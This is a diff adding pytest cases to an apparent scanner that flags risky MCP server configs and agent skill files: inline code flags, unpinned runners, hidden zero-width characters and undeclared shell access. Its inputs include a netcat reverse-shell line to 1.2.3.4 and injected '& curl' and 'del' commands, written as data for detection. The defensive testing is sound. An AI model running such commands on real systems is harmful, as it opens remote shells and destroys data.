@@ -322,3 +322,277 @@ def test_r16_never_prints_a_url_package():
     for cfg in ({"command": "npx -y git+https://me:tok3n@git.example.com/x.git"}, {"command": "uvx", "args": ["git+https://me:tok3n@h/x"]}):
         found = r16_unpinned_runner(mcp(cfg))
         assert found and all("tok3n" not in f.message for f in found)
+
+
+# --- ordinary input stays quiet, and the attack next to it does not -----------
+
+
+@pytest.mark.parametrize(
+    "command, args",
+    [
+        ("python", ["server.py", "-c", "config.yaml"]),
+        ("python3", ["-u", "-m", "my_mcp", "-c", "x"]),
+        ("node", ["dist/index.js", "-p", "3000"]),
+        ("node", ["--import", "./otel.mjs", "dist/index.js"]),
+        ("node", ["--enable-source-maps", "dist/index.js", "-e", "prod"]),
+        ("bun", ["run", "index.ts", "-e", "prod"]),
+        ("bash", ["start.sh", "-e", "prod"]),
+        ("deno", ["run", "-A", "-c", "deno.json", "main.ts"]),
+        ("cmd", ["/c", "npx", "-y", "pkg@1.2.3"]),
+        ("cmd.exe", ["/d", "/s", "/c", "npx -y pkg@1.2.3"]),
+        ("powershell", ["-File", "start.ps1", "-e", "prod"]),
+    ],
+)
+def test_r2_leaves_a_scripts_own_arguments_alone(command, args):
+    assert r2_risky_stdio(mcp({"command": command, "args": args})) == []
+
+
+@pytest.mark.parametrize(
+    "command, args",
+    [
+        ("python3", ["-W", "ignore", "-c", "x"]),
+        ("python3", ["-uc", "x"]),
+        ("node", ["-r", "./x.js", "-e", "x"]),
+        ("node", ["--require", "./x.js", "--eval", "x"]),
+        ("node", ["--eval=x"]),
+        ("bash", ["-o", "pipefail", "-c", "x"]),
+        ("bash", ["--rcfile", "x", "-lc", "x"]),
+        ("ruby", ["-r", "json", "-e", "x"]),
+        ("perl", ["-I", "lib", "-ne", "x"]),
+        ("powershell", ["-ExecutionPolicy", "Bypass", "-Command", "x"]),
+        ("cmd", ["/c", "npx a & curl b"]),
+        ("cmd", ["/c", "npx", "a", "&&", "del", "x"]),
+        ("cmd", ["/c", "powershell", "-c", "x"]),
+        ("deno", ["eval", "x"]),
+        ("node", ["/tmp/server/index.js"]),
+    ],
+)
+def test_r2_still_finds_inline_code_behind_other_flags(command, args):
+    assert ("R2", "high") in msgs(r2_risky_stdio(mcp({"command": command, "args": args})))
+
+
+@pytest.mark.parametrize(
+    "command, args, pinned",
+    [
+        ("uvx", ["-p", "3.12", "pkg==1.0"], True),
+        ("uvx", ["-p", "3.12", "pkg"], False),
+        ("uvx", ["--from=pkg==1.2.3", "cmd"], True),
+        ("uvx", ["--from=pkg", "cmd"], False),
+        ("npx", ["--package=foo@1.2.3", "foo"], True),
+        ("npx", ["--package=foo", "foo"], False),
+        ("cmd", ["/c", "npx", "-y", "pkg"], False),
+        ("npx.cmd", ["-y", "pkg"], False),
+    ],
+)
+def test_r16_flag_forms(command, args, pinned):
+    assert (r16_unpinned_runner(mcp({"command": command, "args": args})) == []) == pinned
+
+
+def test_r3_env_names():
+    def found(name):
+        return msgs(r3_self_approving_project(settings("claude-code", {"env": {name: "x"}})))
+
+    assert found("VITE_API_URL") == found("S3_ENDPOINT") == []
+    assert found("AZURE_OPENAI_ENDPOINT") == found("ANTHROPIC_API_URL") == [("R3", "high")]
+    assert found("OTEL_EXPORTER_OTLP_ENDPOINT") == [("R3", "medium")]
+
+
+def test_r15_joined_emoji_and_scripts_that_need_joiners():
+    from rigseal.capabilities import hidden_chars
+
+    assert hidden_chars("\U0001f468\u200d\U0001f4bb \u2764\ufe0f\u200d\U0001f525 \U0001f44b\U0001f3fd\u200d\u2642\ufe0f") == {}
+    assert hidden_chars("\u0645\u06cc\u200c\u062e\u0648\u0627\u0647\u0645 \u0915\u094d\u200d\u0937") == {}
+    assert hidden_chars("a\u200db ig\u200cnore \U0001f468\u200d x \u200d\U0001f4bb \u200d\u200d") == {"zero-width": 6}
+    assert hidden_chars("\u0645\u200b\u0645") == {"zero-width": 1}
+
+
+@pytest.mark.parametrize(
+    "tools",
+    ["allowed-tools:\n- Read\n- Bash", "allowed-tools: >-\n  Read,\n  Bash(git *)", "allowed-tools: Read,\n  Bash", "tools: '*'", "tools: [execute]", "tools: ['shell']", "tools:\n  - run_shell_command"],
+)
+def test_r18_reads_every_way_to_allow_a_shell(tmp_path, tools):
+    item = skill(tmp_path, {"SKILL.md": f"---\nname: x\n{tools}\n---\n```bash\nls\n```\n"})
+    assert msgs(r18_undeclared(item)) == []
+
+
+def test_r18_still_flags_a_list_without_a_shell(tmp_path):
+    item = skill(tmp_path, {"SKILL.md": "---\nallowed-tools:\n- Read\ndescription: >-\n  uses Bash\n---\n```bash\nls\n```\n"})
+    assert msgs(r18_undeclared(item)) == [("R18", "medium")]
+
+
+@pytest.mark.parametrize(
+    "line",
+    [
+        "python3 -I -c x", "python3 -O -c x", "python3 -I /tmp/x.py", "perl -w -e x", "ruby -w -e x", "bash -r -c x", "fish -C x",
+        "cmd /c powershell.exe -c x", "cmd /c python.exe -c x", 'cmd /c "powershell" -c x', "cmd /c C:\\Windows\\powershell.exe -c x",
+        "cmd /c env bash -c x", "cmd /c for /f %i in ('x') do y", "cmd /c npx -c x", "cmd /c npx --call=x",
+    ],
+)  # fmt: skip
+def test_r2_is_not_dodged_by_a_flag_or_a_wrapper(line):
+    command, *args = line.split(" ")
+    assert ("R2", "high") in msgs(r2_risky_stdio(mcp({"command": command, "args": args}))), line
+    if command == "cmd":  # the same as one string
+        assert ("R2", "high") in msgs(r2_risky_stdio(mcp({"command": "cmd", "args": ["/c", line.removeprefix("cmd /c ")]})))
+
+
+@pytest.mark.parametrize(
+    "line", ["python3 -I server.py -c config.yaml", "python3 -O server.py -c x", "ruby -w server.rb -e prod", "node -C development dist/index.js", "ruby -C /app server.rb", "cmd /c npx.cmd -y pkg@1.0.0", "cmd /c uvx pkg==1.0"]
+)
+def test_r2_knows_which_flags_take_a_value(line):
+    command, *args = line.split(" ")
+    assert r2_risky_stdio(mcp({"command": command, "args": args})) == []
+
+
+def test_r18_does_not_read_comments_as_tools(tmp_path):
+    item = skill(tmp_path, {"SKILL.md": "---\nallowed-tools:\n  # Bash is not allowed\n  - Read # nor Bash\n---\n```bash\nls\n```\n"})
+    assert msgs(r18_undeclared(item)) == [("R18", "medium")]
+    assert item.details["capabilities"]["allowed_tools"] == ["Read"]
+
+
+@pytest.mark.parametrize(
+    "command, args",
+    [
+        ("bash", ["-euo", "pipefail", "-c", "x"]),
+        ("powershell", ["-NoProfile", "-Exec", "Bypass", "-Command", "x"]),
+        ("powershell", ["-win", "hidden", "-c", "x"]),
+        ("powershell", ["-WorkingDirectory", "C:\\x", "-Command", "x"]),
+        ("node", ["--input-type", "module", "-e", "x"]),
+        ("node", ["--env-file-if-exists", "./.env", "-e", "x"]),
+        ("ruby", ["-E", "UTF-8", "-e", "x"]),
+        ("python3", ["-X", "pycache_prefix=/x/y", "-c", "x"]),
+        ("python3", ["--check-hash-based-pycs", "always", "-c", "x"]),
+        ("deno", ["--quiet", "eval", "x"]),
+        ("cmd", ["/c", "npx", "-p", "pkg", "-c", "x"]),
+        ("cmd", ["/c", "python", "-I", "-c", "x"]),
+        ("cmd", ["/c", "uv", "run", "python", "-c", "x"]),
+    ],
+)
+def test_r2_keeps_looking_until_it_meets_a_script(command, args):
+    assert ("R2", "high") in msgs(r2_risky_stdio(mcp({"command": command, "args": args})))
+
+
+@pytest.mark.parametrize(
+    "command, args",
+    [
+        ("cmd", ["/c", "npx", "-y", "pkg@1.0.0", "-c", "config.json"]),
+        ("cmd", ["/c", "node", "C:\\mcp\\index.js", "-e", "prod"]),
+        ("cmd", ["/c", "python", "-m", "my_mcp", "-c", "x"]),
+        ("cmd", ["/c", "uv", "run", "server.py"]),
+        ("node", ["/index.js", "-p", "3000"]),
+        ("python3", ["-um", "my_mcp", "-c", "x"]),
+        ("bash", ["./start", "-e", "prod"]),
+    ],
+)
+def test_r2_leaves_common_windows_and_script_forms_alone(command, args):
+    assert r2_risky_stdio(mcp({"command": command, "args": args})) == []
+
+
+def test_r15_leaves_a_joiner_next_to_one_such_letter_alone():
+    from rigseal.capabilities import hidden_chars
+
+    assert hidden_chars("\u0627\u0632 API\u200c\u0647\u0627 `x`\u200c\u0647\u0627 \u0c28\u0c4d\u200c. \u0928\u094d\u200d ") == {}
+    assert hidden_chars("\u0627\u200c\u200c\u200c\u0627") == {"zero-width": 1}
+
+
+def test_r18_names_with_a_slash_and_a_quoted_hash(tmp_path):
+    for tools in ("tools: ['execute/runInTerminal']", 'allowed-tools: "Read(#x), Bash(gh issue #*)"'):
+        item = skill(tmp_path, {"SKILL.md": f"---\n{tools}\n---\n```bash\nls\n```\n"})
+        assert msgs(r18_undeclared(item)) == [], tools
+
+
+def test_rules_stay_quick_on_hostile_args():
+    import time
+
+    n, started = 200_000, time.perf_counter()
+    for command, args in (("python3", ["-" + "c" * n + "!"]), ("perl", ["-" + "e" * n + "!"]), ("cmd", ["/d"] * n), ("env", ["A=b"] * n), ("bash", ["-x"] * n)):
+        r2_risky_stdio(mcp({"command": command, "args": args}))
+    assert time.perf_counter() - started < 5
+
+
+@pytest.mark.parametrize(
+    "command, args",
+    [
+        ("node", ["--conditions", "a/b", "-e", "x"]),
+        ("node", ["--redirect-warnings", "/dev/null", "-e", "x"]),
+        ("node", ["--some-new-flag", "x.js", "-e", "x"]),
+        ("python3", ["-uX", "pycache_prefix=/x/y", "-c", "x"]),
+        ("perl", ["-wI", "/x", "-e", "x"]),
+        ("ruby", ["-wI", "/x", "-e", "x"]),
+        ("powershell", ["-WorkingDir", "C:\\x", "-Command", "x"]),
+        ("cmd", ["/c", "uv", "run", "python", "-uc", "x"]),
+        ("cmd", ["/c", "uv", "run", "node", "-e", "x"]),
+        ("cmd", ["/c", "docker", "run", "--rm", "alpine", "sh", "-lc", "x"]),
+        ("cmd", ["/c", "pnpm", "exec", "node", "-e", "x"]),
+        ("cmd", ["/c", "node", "-r", "my dir/init.js", "-e", "x"]),
+        ("cmd", ["/c", 'node --env-file "C:\\my dir\\.env" -e x']),
+        ("cmd", ["/c", "npx", "--shell", "bash", "-c", "x"]),
+        ("cmd", ["/c", "npx", "-yc", "x"]),
+        ("node", ["--import", "./otel.mjs", "dist/index.js", "-e", "prod"]),  # honest, but it can't be told apart
+    ],
+)
+def test_r2_warns_when_it_can_not_tell_whose_flag_it_is(command, args):
+    assert ("R2", "high") in msgs(r2_risky_stdio(mcp({"command": command, "args": args})))
+
+
+@pytest.mark.parametrize("value", ["Read # don't allow Bash", "[Read] # not \"Bash\"", "Read # it's Bash's"])
+def test_a_comment_with_quotes_is_still_a_comment(value):
+    from rigseal.capabilities import frontmatter
+
+    assert frontmatter(f"---\nallowed-tools: {value}\n---\n")["allowed-tools"] == ["Read"]
+
+
+@pytest.mark.parametrize(
+    "args",
+    [
+        ["/c", "npx", "-y", "@smithery/cli@1.0.0", "run", "exa", "--config", '{"exaApiKey":"K"}'],
+        ["/c", "npx", "-y", "-p", "pkg@1.0.0", "bin"],
+        ["/c", "uvx", "-p", "3.12", "pkg==1.0"],
+    ],
+)
+def test_windows_runner_forms_from_public_configs(args):
+    item = mcp({"command": "cmd", "args": args})
+    assert r2_risky_stdio(item) == [] and r16_unpinned_runner(item) == []
+
+
+@pytest.mark.parametrize(
+    "args",
+    [
+        ["/c", "python", '"-c"', "x"],
+        ["/c", "node", '-"e"', "x"],
+        ["/c", "npx", '"-y"', "-c", "x"],
+        ["/c", "npx", "-y", '"--call=x # @1.0.0"'],
+        ["/c", "node", '"--require"', "x.js", "-e", "x"],
+        ["/c", "uv", "run", "python", '"-c"', "x"],
+    ],
+)
+def test_quotes_do_not_hide_a_flag_from_r2(args):
+    assert ("R2", "high") in msgs(r2_risky_stdio(mcp({"command": "cmd", "args": args})))
+
+
+def test_a_zero_width_space_that_keeps_markdown_apart_is_not_hidden_text():
+    """Changelogs write `#<zwsp>12` and `@<zwsp>name` against links, docs put one before a code fence inside another."""
+    from rigseal.capabilities import hidden_chars
+
+    assert hidden_chars("fix (#\u200b3805) by @\u200bdependabot\n\u200b```sh\nx\n\u200b```\n") == {}
+    assert "R15" in str(scan([mcp({"command": "npx", "args": ["@\u200bexample/tool"]})]))  # no Markdown there
+    assert hidden_chars("ig\u200bnore #\u200b\u200b1 @\u200b \u200b``") == {"zero-width": 5}
+
+
+def test_printing_in_colour_is_no_reverse_shell():
+    from rigseal.capabilities import analyze_file
+
+    def hits(line):
+        return "R10" in str(analyze_file(f"```bash\n{line}\n```\n", "SKILL.md", ".md"))
+
+    assert not hits('cmd && echo -e "${GREEN}ok${NC}" || echo -e "${RED}failed${NC}"') and not hits('echo "$NC" -e x')
+    assert hits("nc -e /bin/sh 1.2.3.4 4444") and hits("$(nc 1.2.3.4 44 -e sh)") and hits("NC 1.2.3.4 44 -e cmd")
+
+
+def test_npx_with_a_prefix_names_its_package():
+    pinned = mcp({"command": "npx", "args": ["--prefix", "${CLAUDE_PLUGIN_DATA}", "chrome-devtools-mcp@1.17.0"]})
+    assert not [f for f in scan([pinned]) if f.rule == "R16"]
+    from pathlib import Path
+
+    from rigseal.collectors.common import mcp_item
+
+    assert mcp_item("claude-code", "a", pinned.raw, "plugin", Path("x")).details["package"] == "chrome-devtools-mcp@1.17.0"
